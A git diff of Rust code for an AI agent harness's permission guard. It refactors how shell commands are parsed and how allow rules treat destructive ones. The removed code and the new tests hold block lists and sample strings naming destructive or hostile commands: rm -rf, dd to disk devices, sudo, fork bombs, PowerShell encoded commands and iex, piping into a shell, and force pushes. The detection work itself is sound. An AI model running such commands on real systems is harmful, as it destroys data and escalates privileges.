@@ -11,6 +11,8 @@ use serde::{Deserialize, Serialize};
 use serde_json::Value;
 
 use crate::HarnessError;
+pub use crate::command_line::is_safe_bypass_command;
+use crate::command_line::{CommandLine, command_line_of};
 
 /// Product-level 4-state permission mode mapped onto Mutsuki's `AgentPermissionMode`
 /// plus harness auto-approval and safety guard behavior.
@@ -169,10 +171,7 @@ impl PermissionModeRegistry {
     }
 
     pub fn global_default(&self) -> Option<LiliaPermissionMode> {
-        self.state
-            .lock()
-            .ok()
-            .and_then(|guard| guard.default_mode)
+        self.state.lock().ok().and_then(|guard| guard.default_mode)
     }
 
     pub fn set_global_default(&self, mode: LiliaPermissionMode) -> Result<(), HarnessError> {
@@ -312,13 +311,16 @@ impl PermissionModeRegistry {
     }
 
     /// Deny and ask rules for `terminal.exec` also bind the tools that run commands as a
-    /// long-lived process. An allow rule covers a destructive command only if it names one.
+    /// long-lived process. An allow rule covers a destructive command only if it names what makes it
+    /// one.
     pub fn evaluate_rule(
         &self,
         tool_name: &str,
         command: Option<&str>,
         path: Option<&str>,
     ) -> Option<PermissionRuleAction> {
+        let command = command.map(CommandLine::new);
+        let command = command.as_ref();
         let own = self.evaluate_named_rule(tool_name, command, path);
         if tool_name == TERMINAL_EXEC_TOOL_NAME || !runs_shell_command(tool_name) {
             return own;
@@ -333,19 +335,14 @@ impl PermissionModeRegistry {
     fn evaluate_named_rule(
         &self,
         tool_name: &str,
-        command: Option<&str>,
+        command: Option<&CommandLine>,
         path: Option<&str>,
     ) -> Option<PermissionRuleAction> {
         let rules = self.rules.lock().ok()?;
         let mut saw_ask = false;
         let mut saw_allow = false;
         for rule in rules.iter() {
-            if !rule.enabled
-                || !rule_matches(rule, tool_name, command, path)
-                || (rule.action == PermissionRuleAction::Allow
-                    && needs_person(tool_name, command)
-                    && !names_destructive_command(rule, command))
-            {
+            if !rule.enabled || !rule_matches(rule, tool_name, command, path) {
                 continue;
             }
             match rule.action {
@@ -535,15 +532,14 @@ fn parse_persisted_permission_modes(raw: &str) -> PersistedPermissionModes {
     {
         return parsed;
     }
-    let conversations = serde_json::from_str::<BTreeMap<String, LiliaPermissionMode>>(raw).unwrap_or_else(
-        |_| {
+    let conversations = serde_json::from_str::<BTreeMap<String, LiliaPermissionMode>>(raw)
+        .unwrap_or_else(|_| {
             serde_json::from_str::<BTreeMap<String, AgentPermissionMode>>(raw)
                 .unwrap_or_default()
                 .into_iter()
                 .map(|(k, v)| (k, LiliaPermissionMode::from_agent_mode(v)))
                 .collect()
-        },
-    );
+        });
     PersistedPermissionModes {
         default_mode: None,
         conversations,
@@ -562,22 +558,7 @@ pub fn approval_can_become_rule(tool_name: &str, input: Option<&Value>) -> bool 
     let command = input.and_then(|input| extract_command_and_paths_from_args(input).0);
     grant_can_last(tool_name)
         && (!runs_shell_command(tool_name)
-            || command.as_deref().is_some_and(is_safe_bypass_command))
-}
-
-/// Whether the call runs a command that only a person, or a rule naming it, lets through.
-fn needs_person(tool_name: &str, command: Option<&str>) -> bool {
-    runs_shell_command(tool_name) && command.is_some_and(|command| !is_safe_bypass_command(command))
-}
-
-/// Whether the rule, which matches `command`, was written for destructive commands. Letter case
-/// counts here: `git branch -d` is not `git branch -D`.
-fn names_destructive_command(rule: &PermissionRule, command: Option<&str>) -> bool {
-    let (Some(prefix), Some(command)) = (rule.command_prefix.as_deref(), command) else {
-        return false;
-    };
-    let arguments = |text: &str| split_tokens(text).into_iter().skip(1).collect::<Vec<_>>();
-    !is_safe_bypass_command(prefix) && arguments(command).starts_with(&arguments(prefix))
+            || command.is_some_and(|text| !text.is_empty() && is_safe_bypass_command(&text)))
 }
 
 fn ensure_grant_can_last(tool_name: &str) -> Result<(), HarnessError> {
@@ -609,10 +590,11 @@ pub(crate) fn runs_shell_command(tool_name: &str) -> bool {
 }
 
 pub fn extract_command_and_paths_from_args(args: &Value) -> (Option<String>, Vec<String>) {
+    let typed = args.get("process_id").and_then(|_| args.get("text"));
     let command = args
         .get("command")
         .or_else(|| args.get("cmd"))
-        .or_else(|| args.get("process_id").and_then(|_| args.get("text")))
+        .or(typed)
         .and_then(Value::as_str)
         .map(str::trim)
         .filter(|v| !v.is_empty())
@@ -623,17 +605,12 @@ pub fn extract_command_and_paths_from_args(args: &Value) -> (Option<String>, Vec
                 .and_then(Value::as_str)
                 .map(str::trim)
                 .filter(|v| !v.is_empty())?;
-            let mut joined = program.to_owned();
-            if let Some(arg_list) = args.get("args").and_then(Value::as_array) {
-                for item in arg_list {
-                    if let Some(s) = item.as_str() {
-                        joined.push(' ');
-                        joined.push_str(s);
-                    }
-                }
-            }
-            Some(joined)
-        });
+            let arguments = args.get("args").and_then(Value::as_array);
+            let arguments = arguments.into_iter().flatten().filter_map(Value::as_str);
+            Some(command_line_of(program, arguments))
+        })
+        // Enter alone starts nothing, unlike a call whose command is missing.
+        .or_else(|| typed.and_then(Value::as_str).map(|_| String::new()));
     let mut paths = Vec::new();
     for key in [
         "path",
@@ -662,855 +639,30 @@ pub fn extract_command_and_path_from_args(args: &Value) -> (Option<String>, Opti
     (command, paths.into_iter().next())
 }
 
-fn contains_chain_or_subshell(text: &str) -> bool {
-    let bytes = text.as_bytes();
-    let mut in_single = false;
-    let mut in_double = false;
-    let mut i = 0usize;
-    while i < bytes.len() {
-        let b = bytes[i];
-        if b == b'\\' && !in_single && i + 1 < bytes.len() {
-            i += 2;
-            continue;
-        }
-        if b == b'\'' && !in_double {
-            in_single = !in_single;
-            i += 1;
-            continue;
-        }
-        if b == b'"' && !in_single {
-            in_double = !in_double;
-            i += 1;
-            continue;
-        }
-        if !in_single {
-            if bytes[i..].starts_with(b"$(") || b == b'`' {
-                return true;
-            }
-            if !in_double
-                && (bytes[i..].starts_with(b"<(")
-                    || bytes[i..].starts_with(b">(")
-                    || matches!(
-                        b,
-                        b'&' | b';'
-                            | b'|'
-                            | b'>'
-                            | b'<'
-                            | b'('
-                            | b')'
-                            | b'{'
-                            | b'}'
-                            | b'\n'
-                            | b'\r'
-                    ))
-            {
-                return true;
-            }
-        }
-        i += 1;
-    }
-    false
-}
-
-fn contains_single_pipe(text: &str) -> bool {
-    let bytes = text.as_bytes();
-    let mut in_single = false;
-    let mut in_double = false;
-    let mut i = 0usize;
-    while i < bytes.len() {
-        let b = bytes[i];
-        if b == b'\\' && !in_single && i + 1 < bytes.len() {
-            i += 2;
-            continue;
-        }
-        if b == b'\'' && !in_double {
-            in_single = !in_single;
-            i += 1;
-            continue;
-        }
-        if b == b'"' && !in_single {
-            in_double = !in_double;
-            i += 1;
-            continue;
-        }
-        if !in_single && !in_double && b == b'|' {
-            if bytes[i..].starts_with(b"||") {
-                i += 2;
-                continue;
-            }
-            return true;
-        }
-        i += 1;
-    }
-    false
-}
-
-fn split_shell_segments(command: &str) -> Vec<&str> {
-    let mut segments = Vec::new();
-    let bytes = command.as_bytes();
-    let mut start = 0usize;
-    let mut i = 0usize;
-    let mut in_single = false;
-    let mut in_double = false;
-    while i < bytes.len() {
-        let b = bytes[i];
-        if b == b'\\' && !in_single && i + 1 < bytes.len() {
-            i += 2;
-            continue;
-        }
-        if b == b'\'' && !in_double {
-            in_single = !in_single;
-            i += 1;
-            continue;
-        }
-        if b == b'"' && !in_single {
-            in_double = !in_double;
-            i += 1;
-            continue;
-        }
-        if !in_single && !in_double {
-            let sep_len = if bytes[i..].starts_with(b"&&")
-                || bytes[i..].starts_with(b"||")
-                || bytes[i..].starts_with(b">>")
-                || bytes[i..].starts_with(b"<<")
-                || bytes[i..].starts_with(b"<(")
-                || bytes[i..].starts_with(b">(")
-                || bytes[i..].starts_with(b"|&")
-                || bytes[i..].starts_with(b"&>")
-            {
-                2
-            } else if matches!(b, b';' | b'|' | b'&' | b'>' | b'<' | b'\n' | b'\r') {
-                1
-            } else {
-                0
-            };
-            if sep_len > 0 {
-                let seg = command[start..i].trim();
-                if !seg.is_empty() {
-                    segments.push(seg);
-                }
-                i += sep_len;
-                start = i;
-                continue;
-            }
-        }
-        i += 1;
-    }
-    let tail = command[start..].trim();
-    if !tail.is_empty() {
-        segments.push(tail);
-    }
-    segments
-}
-
-fn tokenize_segment(segment: &str) -> Vec<String> {
-    let tokens = split_tokens(segment).into_iter();
-    tokens.map(|token| token.to_ascii_lowercase()).collect()
-}
-
-fn split_tokens(segment: &str) -> Vec<String> {
-    let mut tokens = Vec::new();
-    let mut current = String::new();
-    let mut in_single = false;
-    let mut in_double = false;
-    let mut chars = segment.chars().peekable();
-    while let Some(ch) = chars.next() {
-        if ch == '\\'
-            && !in_single
-            && let Some(next) = chars.next()
-        {
-            current.push(next);
-            continue;
-        }
-        if ch == '\'' && !in_double {
-            in_single = !in_single;
-            continue;
-        }
-        if ch == '"' && !in_single {
-            in_double = !in_double;
-            continue;
-        }
-        if ch.is_whitespace() && !in_single && !in_double {
-            if !current.is_empty() {
-                tokens.push(std::mem::take(&mut current));
-            }
-            continue;
-        }
-        current.push(ch);
-    }
-    if !current.is_empty() {
-        tokens.push(current);
-    }
-    tokens
-}
-
-fn is_env_assignment_token(tok: &str) -> bool {
-    let Some((name, _)) = tok.split_once('=') else {
-        return false;
-    };
-    !name.is_empty()
-        && !name.starts_with('-')
-        && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
-}
-
-fn normalize_command_tokens(segment: &str, strip_env_wrappers: bool) -> Vec<String> {
-    let stripped = segment
-        .trim()
-        .trim_start_matches(['(', '{'])
-        .trim_end_matches([')', '}'])
-        .trim();
-    let mut tokens = tokenize_segment(stripped);
-    if tokens.is_empty() {
-        return tokens;
-    }
-    let mut idx = 0usize;
-    if strip_env_wrappers {
-        loop {
-            while idx < tokens.len() && is_env_assignment_token(&tokens[idx]) {
-                idx += 1;
-            }
-            let Some(tok) = tokens.get(idx) else {
-                return Vec::new();
-            };
-            if command_basename(tok) == "env" {
-                idx += 1;
-                while idx < tokens.len() {
-                    let arg = &tokens[idx];
-                    if is_env_assignment_token(arg) {
-                        idx += 1;
-                        continue;
-                    }
-                    if matches!(
-                        arg.as_str(),
-                        "-u" | "--unset" | "-c" | "--chdir" | "-s" | "--split-string"
-                    ) {
-                        idx += 2;
-                        continue;
-                    }
-                    if arg.starts_with('-') {
-                        idx += 1;
-                        continue;
-                    }
-                    break;
-                }
-                continue;
-            }
-            break;
-        }
-    }
-    if idx >= tokens.len() {
-        return Vec::new();
-    }
-    let mut normalized = tokens.split_off(idx);
-    normalized[0] = command_basename(&normalized[0]).to_owned();
-    normalized
-}
-
-fn command_basename(token: &str) -> &str {
-    let base = token.rsplit(['/', '\\']).next().unwrap_or(token);
-    base.strip_suffix(".exe").unwrap_or(base)
-}
-
-fn has_short_c_flag(arg: &str) -> bool {
-    arg == "-c"
-        || arg == "--command"
-        || (arg.starts_with('-') && !arg.starts_with("--") && arg[1..].contains('c'))
-}
-
-fn extract_git_subcommand(args: &[String]) -> Option<(&str, &[String])> {
-    let mut i = 0usize;
-    while i < args.len() {
-        let arg = args[i].as_str();
-        if matches!(
-            arg,
-            "-c" | "--git-dir"
-                | "--work-tree"
-                | "--namespace"
-                | "--super-prefix"
-                | "--exec-path"
-                | "--config-env"
-        ) {
-            i += 2;
-            continue;
-        }
-        if arg.starts_with('-') {
-            i += 1;
-            continue;
-        }
-        return Some((arg, &args[i + 1..]));
-    }
-    None
-}
-
-fn is_dangerous_segment(tokens: &[String]) -> bool {
-    let Some(raw_cmd) = tokens.first() else {
-        return false;
-    };
-    let cmd = command_basename(raw_cmd);
-    let args = &tokens[1..];
-
-    if matches!(
-        cmd,
-        "sudo"
-            | "su"
-            | "doas"
-            | "shutdown"
-            | "reboot"
-            | "halt"
-            | "poweroff"
-            | "fdisk"
-            | "parted"
-            | "diskpart"
-            | "format"
-            | "mkfs"
-            | "chmod"
-            | "chown"
-            | "truncate"
-    ) || cmd.starts_with("mkfs.")
-    {
-        return true;
-    }
-
-    if cmd == "dd" {
-        return args.iter().any(|arg| {
-            arg.starts_with("if=") || arg.starts_with("of=/dev/") || arg.starts_with("of=\\\\.\\")
-        });
-    }
-
-    if cmd == "rm" {
-        let mut recursive = false;
-        let mut force = false;
-        let mut has_root_or_wildcard = false;
-        for arg in args {
-            if arg.starts_with("--") {
-                if arg == "--recursive" {
-                    recursive = true;
-                } else if arg == "--force" {
-                    force = true;
-                }
-            } else if arg.starts_with('-') && arg.len() > 1 {
-                for ch in arg[1..].chars() {
-                    if ch == 'r' || ch == 'R' {
-                        recursive = true;
-                    } else if ch == 'f' {
-                        force = true;
-                    }
-                }
-            } else if matches!(arg.as_str(), "/" | "/*" | "~" | "~/*" | "$home" | "*") {
-                has_root_or_wildcard = true;
-            }
-        }
-        if recursive || (force && has_root_or_wildcard) {
-            return true;
-        }
-    }
-
-    if cmd == "del" {
-        let has_s = args.iter().any(|a| a == "/s" || a.contains("/s"));
-        let has_f_or_q = args
-            .iter()
-            .any(|a| a == "/f" || a == "/q" || a.contains("/f") || a.contains("/q"));
-        if has_s && has_f_or_q {
-            return true;
-        }
-    }
-
-    if matches!(cmd, "rmdir" | "rd")
-        && args
-            .iter()
-            .any(|a| a == "/s" || a == "/q" || a.contains("/s"))
-    {
-        return true;
-    }
-
-    if matches!(cmd, "remove-item" | "ri") {
-        let recurse = args.iter().any(|a| a == "-recurse" || a == "-r");
-        let force = args.iter().any(|a| a == "-force" || a == "-fo");
-        if recurse || force {
-            return true;
-        }
-    }
-
-    if matches!(cmd, "python" | "python3" | "py") && args.iter().any(|a| has_short_c_flag(a)) {
-        return true;
-    }
-
-    if matches!(cmd, "node" | "nodejs" | "bun")
-        && args
-            .iter()
-            .any(|a| a == "-e" || a == "--eval" || a == "-p" || a == "--print")
-    {
-        return true;
-    }
-
-    if cmd == "deno" && args.first().is_some_and(|a| a == "eval") {
-        return true;
-    }
-
-    if matches!(cmd, "perl" | "ruby")
-        && args
-            .iter()
-            .any(|a| a == "-e" || a == "-E" || (a.starts_with("-e") && a.len() > 2))
-    {
-        return true;
-    }
-
-    if cmd == "php" && args.iter().any(|a| a == "-r" || a == "--run") {
-        return true;
-    }
-
-    if cmd == "find"
-        && args
-            .iter()
-            .any(|a| matches!(a.as_str(), "-exec" | "-execdir" | "-ok" | "-delete"))
-    {
-        return true;
-    }
-
-    if cmd == "xargs" {
-        return true;
-    }
-
-    if matches!(cmd, "pwsh" | "powershell")
-        && args
-            .iter()
-            .any(|a| matches!(a.as_str(), "-e" | "-ec" | "-en" | "-enc" | "-encodedcommand"))
-    {
-        return true;
-    }
-
-    if matches!(cmd, "iex" | "invoke-expression")
-        || args.iter().any(|a| a == "iex" || a == "invoke-expression")
-    {
-        return true;
-    }
-
-    if cmd == "git"
-        && let Some((sub, sub_args)) = extract_git_subcommand(args)
-    {
-        let has_short = |flags: &[char]| {
-            sub_args
-                .iter()
-                .any(|a| a.starts_with('-') && !a.starts_with("--") && a.contains(flags))
-        };
-        let forces = has_short(&['f']) || sub_args.iter().any(|a| a.starts_with("--force"));
-        // Rewrites or removes what others may have fetched. A refspec does so with `+` or `:`.
-        if sub == "push"
-            && (forces
-                || has_short(&['d'])
-                || sub_args.iter().any(|a| {
-                    matches!(a.as_str(), "--delete" | "--mirror" | "--prune")
-                        || a.starts_with(['+', ':'])
-                }))
-        {
-            return true;
-        }
-        // Letter case is gone here, so deleting only merged branches (`-d`) counts as well.
-        if sub == "branch"
-            && (forces || has_short(&['d']) || sub_args.iter().any(|a| a == "--delete"))
-        {
-            return true;
-        }
-        if sub == "stash"
-            && sub_args
-                .first()
-                .is_some_and(|a| matches!(a.as_str(), "drop" | "clear"))
-        {
-            return true;
-        }
-        if sub == "worktree" && forces && sub_args.iter().any(|a| a == "remove") {
-            return true;
-        }
-        if sub == "reset" && sub_args.iter().any(|a| a == "--hard") {
-            return true;
-        }
-        if sub == "clean"
-            && sub_args
-                .iter()
-                .any(|a| (a.starts_with('-') && a.contains('f')) || a == "--force")
-        {
-            return true;
-        }
-        if sub == "checkout" && sub_args.iter().any(|a| a == "--" || a == ".") {
-            return true;
-        }
-        if sub == "restore" && !sub_args.is_empty() {
-            return true;
-        }
-    }
-
-    false
-}
-
-fn contains_command_substitution(text: &str) -> bool {
-    let bytes = text.as_bytes();
-    let mut in_single = false;
-    let mut i = 0usize;
-    while i < bytes.len() {
-        let b = bytes[i];
-        if b == b'\\' && !in_single && i + 1 < bytes.len() {
-            i += 2;
-            continue;
-        }
-        if b == b'\'' {
-            in_single = !in_single;
-            i += 1;
-            continue;
-        }
-        if !in_single && (bytes[i..].starts_with(b"$(") || b == b'`') {
-            return true;
-        }
-        i += 1;
-    }
-    false
-}
-
-fn is_shell_wrapper_segment(tokens: &[String]) -> bool {
-    let Some(raw_cmd) = tokens.first() else {
-        return false;
-    };
-    let cmd = command_basename(raw_cmd);
-    let args = &tokens[1..];
-    if matches!(cmd, "sh" | "bash" | "zsh" | "dash" | "ksh") {
-        return args.iter().any(|a| has_short_c_flag(a));
-    }
-    if cmd == "cmd" {
-        return args.iter().any(|a| {
-            matches!(a.as_str(), "/c" | "/k") || a.starts_with("/c:") || a.starts_with("/k:")
-        });
-    }
-    if matches!(cmd, "pwsh" | "powershell") {
-        return args.iter().any(|a| matches!(a.as_str(), "-c" | "-command"));
-    }
-    false
-}
-
-/// Returns `true` for routine workspace commands eligible for safe auto-approval in
-/// `LiliaPermissionMode::Bypass`, while requiring explicit approval for destructive or
-/// irreversible system/remote operations.
-pub fn is_safe_bypass_command(command: &str) -> bool {
-    const MAX_BYPASS_SEGMENTS: usize = 64;
-    let trimmed = command.trim();
-    if trimmed.is_empty() {
-        return false;
-    }
-    let lower = trimmed.to_ascii_lowercase();
-    if lower.contains(":(){") || contains_command_substitution(trimmed) {
-        return false;
-    }
-
-    let initial = split_shell_segments(trimmed);
-    if initial.is_empty() {
-        return false;
-    }
-    let initial_pipe = contains_single_pipe(trimmed);
-    let mut queue: Vec<(String, bool, usize)> = initial
-        .into_iter()
-        .enumerate()
-        .map(|(i, seg)| (seg.to_owned(), initial_pipe, i))
-        .collect();
-
-    let mut idx = 0usize;
-    while idx < queue.len() {
-        if queue.len() > MAX_BYPASS_SEGMENTS {
-            return false;
-        }
-        let (segment, scope_has_pipe, segment_idx) = queue[idx].clone();
-        idx += 1;
-        for sub in extract_subshell_fragments(&segment) {
-            let sub_pipe = contains_single_pipe(sub);
-            for (sub_idx, sub_seg) in split_shell_segments(sub).into_iter().enumerate() {
-                queue.push((sub_seg.to_owned(), sub_pipe, sub_idx));
-            }
-        }
-        let tokens = normalize_command_tokens(&segment, true);
-        if tokens.is_empty() {
-            continue;
-        }
-        if is_dangerous_segment(&tokens) {
-            return false;
-        }
-        // Piping remote downloaders or untrusted stdout directly into a shell interpreter.
-        if scope_has_pipe && segment_idx > 0 {
-            let cmd = command_basename(&tokens[0]);
-            if matches!(
-                cmd,
-                "sh" | "bash"
-                    | "zsh"
-                    | "dash"
-                    | "ksh"
-                    | "pwsh"
-                    | "powershell"
-                    | "cmd"
-                    | "python"
-                    | "python3"
-                    | "perl"
-                    | "ruby"
-            ) {
-                return false;
-            }
-        }
-        if is_shell_wrapper_segment(&tokens) {
-            let Some(inner) = extract_shell_wrapper_payload(&segment) else {
-                return false;
-            };
-            if inner.to_ascii_lowercase().contains(":(){")
-                || contains_command_substitution(&inner)
-            {
-                return false;
-            }
-            let inner_segs = split_shell_segments(&inner);
-            if inner_segs.is_empty() {
-                return false;
-            }
-            let inner_pipe = contains_single_pipe(&inner);
-            for (inner_idx, inner_seg) in inner_segs.into_iter().enumerate() {
-                queue.push((inner_seg.to_owned(), inner_pipe, inner_idx));
-            }
-        }
-    }
-    true
-}
-
-fn matches_prefix_tokens(
-    prefix_tokens: &[String],
-    candidate: &str,
-    strip_env_wrappers: bool,
-) -> bool {
-    let actual_tokens = normalize_command_tokens(candidate, strip_env_wrappers);
-    if actual_tokens.len() < prefix_tokens.len() {
-        return false;
-    }
-    let mut normalized_prefix = prefix_tokens.to_vec();
-    normalized_prefix[0] = command_basename(&normalized_prefix[0]).to_owned();
-    actual_tokens
-        .iter()
-        .zip(normalized_prefix.iter())
-        .all(|(actual, expected)| actual == expected)
-}
-
-fn find_matching_delim(bytes: &[u8], start: usize, open: u8, close: u8) -> Option<usize> {
-    let mut depth = 1usize;
-    let mut j = start;
-    let mut in_single = false;
-    let mut in_double = false;
-    while j < bytes.len() {
-        let b = bytes[j];
-        if b == b'\\' && !in_single && j + 1 < bytes.len() {
-            j += 2;
-            continue;
-        }
-        if b == b'\'' && !in_double {
-            in_single = !in_single;
-            j += 1;
-            continue;
-        }
-        if b == b'"' && !in_single {
-            in_double = !in_double;
-            j += 1;
-            continue;
-        }
-        if !in_single && !in_double {
-            if b == open {
-                depth += 1;
-            } else if b == close {
-                depth -= 1;
-                if depth == 0 {
-                    return Some(j);
-                }
-            }
-        }
-        j += 1;
-    }
-    None
-}
-
-fn extract_subshell_fragments(text: &str) -> Vec<&str> {
-    let mut fragments = Vec::new();
-    let bytes = text.as_bytes();
-    let mut i = 0usize;
-    let mut in_single = false;
-    let mut in_double = false;
-    while i < bytes.len() {
-        let b = bytes[i];
-        if b == b'\\' && !in_single && i + 1 < bytes.len() {
-            i += 2;
-            continue;
-        }
-        if b == b'\'' && !in_double {
-            in_single = !in_single;
-            i += 1;
-            continue;
-        }
-        if b == b'"' && !in_single {
-            in_double = !in_double;
-            i += 1;
-            continue;
-        }
-        if !in_single {
-            if bytes[i..].starts_with(b"$(")
-                || (!in_double && (bytes[i..].starts_with(b"<(") || bytes[i..].starts_with(b">(")))
-            {
-                let start = i + 2;
-                if let Some(end) = find_matching_delim(bytes, start, b'(', b')') {
-                    fragments.push(&text[start..end]);
-                    i = end + 1;
-                    continue;
-                }
-            }
-            if b == b'`' {
-                let start = i + 1;
-                let mut j = start;
-                while j < bytes.len() {
-                    if bytes[j] == b'\\' && j + 1 < bytes.len() {
-                        j += 2;
-                        continue;
-                    }
-                    if bytes[j] == b'`' {
-                        fragments.push(&text[start..j]);
-                        i = j + 1;
-                        break;
-                    }
-                    j += 1;
-                }
-                if j < bytes.len() {
-                    continue;
-                }
-            }
-            if !in_double && b == b'(' {
-                let start = i + 1;
-                if let Some(end) = find_matching_delim(bytes, start, b'(', b')') {
-                    fragments.push(&text[start..end]);
-                    i = end + 1;
-                    continue;
-                }
-            }
-            if !in_double && b == b'{' {
-                let start = i + 1;
-                if let Some(end) = find_matching_delim(bytes, start, b'{', b'}') {
-                    fragments.push(&text[start..end]);
-                    i = end + 1;
-                    continue;
-                }
-            }
-        }
-        i += 1;
-    }
-    fragments
-}
-
-fn extract_shell_wrapper_payload(segment: &str) -> Option<String> {
-    let tokens = normalize_command_tokens(segment, true);
-    if tokens.is_empty() {
-        return None;
-    }
-    let cmd = command_basename(&tokens[0]);
-    if cmd == "cmd" {
-        for (idx, tok) in tokens.iter().enumerate().skip(1) {
-            if tok == "/c" || tok == "/k" {
-                let rest = tokens[idx + 1..].join(" ");
-                return (!rest.trim().is_empty()).then_some(rest);
-            }
-            if let Some(after) = tok.strip_prefix("/c:").or_else(|| tok.strip_prefix("/k:")) {
-                let mut parts = vec![after.to_owned()];
-                parts.extend(tokens[idx + 1..].iter().cloned());
-                let joined = parts.join(" ");
-                return (!joined.trim().is_empty()).then_some(joined);
-            }
-        }
-        return None;
-    }
-    if matches!(cmd, "sh" | "bash" | "zsh" | "dash" | "ksh") {
-        for (idx, tok) in tokens.iter().enumerate().skip(1) {
-            if tok.starts_with('-') && !tok.starts_with("--") {
-                if let Some(c_pos) = tok[1..].find('c') {
-                    let after_c = &tok[1 + c_pos + 1..];
-                    if !after_c.is_empty() {
-                        let mut parts = vec![after_c.to_owned()];
-                        parts.extend(tokens[idx + 1..].iter().cloned());
-                        let joined = parts.join(" ");
-                        return (!joined.trim().is_empty()).then_some(joined);
-                    }
-                    let rest = tokens[idx + 1..].join(" ");
-                    return (!rest.trim().is_empty()).then_some(rest);
-                }
-            } else if tok == "--command" {
-                let rest = tokens[idx + 1..].join(" ");
-                return (!rest.trim().is_empty()).then_some(rest);
-            }
-        }
-        return None;
-    }
-    if matches!(cmd, "pwsh" | "powershell") {
-        for (idx, tok) in tokens.iter().enumerate().skip(1) {
-            if matches!(tok.as_str(), "-c" | "-command") {
-                let rest = tokens[idx + 1..].join(" ");
-                return (!rest.trim().is_empty()).then_some(rest);
-            }
-        }
-    }
-    None
-}
-
-fn command_prefix_matches(prefix: &str, actual_cmd: &str, action: PermissionRuleAction) -> bool {
-    let prefix_tokens = tokenize_segment(prefix);
-    if prefix_tokens.is_empty() {
-        return false;
-    }
-    match action {
-        PermissionRuleAction::Allow => {
-            if contains_chain_or_subshell(actual_cmd) {
-                return false;
-            }
-            matches_prefix_tokens(&prefix_tokens, actual_cmd, false)
-        }
-        PermissionRuleAction::Deny | PermissionRuleAction::Ask => {
-            if matches_prefix_tokens(&prefix_tokens, actual_cmd, true) {
-                return true;
-            }
-            let mut queue: Vec<String> = split_shell_segments(actual_cmd)
-                .into_iter()
-                .map(str::to_owned)
-                .collect();
-            let mut idx = 0usize;
-            while idx < queue.len() && idx < 64 {
-                let seg = queue[idx].clone();
-                idx += 1;
-                if matches_prefix_tokens(&prefix_tokens, &seg, true) {
-                    return true;
-                }
-                for sub in extract_subshell_fragments(&seg) {
-                    for sub_seg in split_shell_segments(sub) {
-                        queue.push(sub_seg.to_owned());
-                    }
-                }
-                if let Some(inner) = extract_shell_wrapper_payload(&seg) {
-                    for sub_seg in split_shell_segments(&inner) {
-                        queue.push(sub_seg.to_owned());
-                    }
-                }
-            }
-            false
-        }
-    }
-}
-
 fn rule_matches(
     rule: &PermissionRule,
     tool_name: &str,
-    command: Option<&str>,
+    command: Option<&CommandLine>,
     path: Option<&str>,
 ) -> bool {
     if !glob_matches(&rule.tool, tool_name.trim()) {
         return false;
     }
-    if let Some(prefix) = rule.command_prefix.as_deref() {
-        let Some(actual_cmd) = command.map(str::trim) else {
-            return false;
-        };
-        if !command_prefix_matches(prefix, actual_cmd, rule.action) {
-            return false;
+    let runs_command = runs_shell_command(tool_name);
+    let covers_command = match (rule.command_prefix.as_deref(), command) {
+        (Some(_), None) => false,
+        (Some(prefix), Some(line)) if rule.action == PermissionRuleAction::Allow => {
+            line.is_covered_by(prefix, runs_command)
         }
+        (Some(prefix), Some(line)) => line.starts_any(prefix),
+        (None, line) => {
+            rule.action != PermissionRuleAction::Allow
+                || !runs_command
+                || !line.is_some_and(CommandLine::needs_person)
+        }
+    };
+    if !covers_command {
+        return false;
     }
     if let Some(pattern) = rule.path_glob.as_deref() {
         let Some(actual_path) = path.map(str::trim) else {
@@ -1912,7 +1064,10 @@ mod tests {
         std::fs::write(&path, r#"{"task-legacy-1":"bypass"}"#).expect("write legacy flat json");
         let registry = PermissionModeRegistry::open(&path).expect("open legacy");
         assert_eq!(registry.global_default(), None);
-        assert_eq!(registry.lilia_mode_for(&conversation_a), Some(LiliaPermissionMode::Bypass));
+        assert_eq!(
+            registry.lilia_mode_for(&conversation_a),
+            Some(LiliaPermissionMode::Bypass)
+        );
 
         registry
             .set_global_default(LiliaPermissionMode::Bypass)
@@ -1923,29 +1078,34 @@ mod tests {
 
         let reopened = PermissionModeRegistry::open(&path).expect("reopen envelope");
         assert_eq!(reopened.global_default(), Some(LiliaPermissionMode::Bypass));
-        assert_eq!(reopened.lilia_mode_for(&conversation_a), Some(LiliaPermissionMode::Bypass));
+        assert_eq!(
+            reopened.lilia_mode_for(&conversation_a),
+            Some(LiliaPermissionMode::Bypass)
+        );
         assert_eq!(
             reopened.lilia_mode_for(&conversation_b),
             Some(LiliaPermissionMode::AutoEdit)
         );
     }
 
+    /// What one allow rule decides about `command`.
+    fn decide(rule: Option<&str>, tool: &str, command: &str) -> Option<PermissionRuleAction> {
+        let registry = PermissionModeRegistry::in_memory();
+        registry
+            .upsert_rule(PermissionRule {
+                id: "rule".into(),
+                tool: tool.into(),
+                command_prefix: rule.map(str::to_owned),
+                path_glob: None,
+                action: PermissionRuleAction::Allow,
+                enabled: true,
+            })
+            .unwrap();
+        registry.evaluate_rule(TERMINAL_EXEC_TOOL_NAME, Some(command), None)
+    }
+
     #[test]
     fn an_allow_rule_covers_a_destructive_command_only_if_it_names_one() {
-        let decide = |rule: Option<&str>, tool: &str, command: &str| {
-            let registry = PermissionModeRegistry::in_memory();
-            registry
-                .upsert_rule(PermissionRule {
-                    id: "rule".into(),
-                    tool: tool.into(),
-                    command_prefix: rule.map(str::to_owned),
-                    path_glob: None,
-                    action: PermissionRuleAction::Allow,
-                    enabled: true,
-                })
-                .unwrap();
-            registry.evaluate_rule(TERMINAL_EXEC_TOOL_NAME, Some(command), None)
-        };
         let allowed = Some(PermissionRuleAction::Allow);
         for (rule, command) in [
             ("git push", "git push origin x"),
@@ -1988,6 +1148,763 @@ mod tests {
         }
     }
 
+    fn direct(program: &str, args: &[&str]) -> String {
+        let input = serde_json::json!({ "program": program, "args": args });
+        extract_command_and_paths_from_args(&input).0.unwrap()
+    }
+
+    #[test]
+    fn arguments_are_judged_as_the_program_gets_them() {
+        for (program, args) in [
+            ("rm", &["it's.txt", "-rf", "keep.txt"][..]),
+            ("rm", &["-r", "a b"]),
+            ("C:\\Program Files\\Git\\cmd\\git.exe", &["push", "-f"]),
+            ("bash", &["-c", "echo \"it's\"; rm -rf \"a b\""]),
+            ("cmd", &["/c", "C:\\tools\\git.exe push -f"]),
+        ] {
+            let command = direct(program, args);
+            assert!(!is_safe_bypass_command(&command), "{command}");
+        }
+        // No shell reads these.
+        for (program, args) in [
+            ("git", &["commit", "-m", "Fix; rm -rf\n`x` $(y) > z"][..]),
+            ("rg", &["a|sh", "--glob", "{a,b}"]),
+            ("git", &["log", "HEAD@{1}"]),
+        ] {
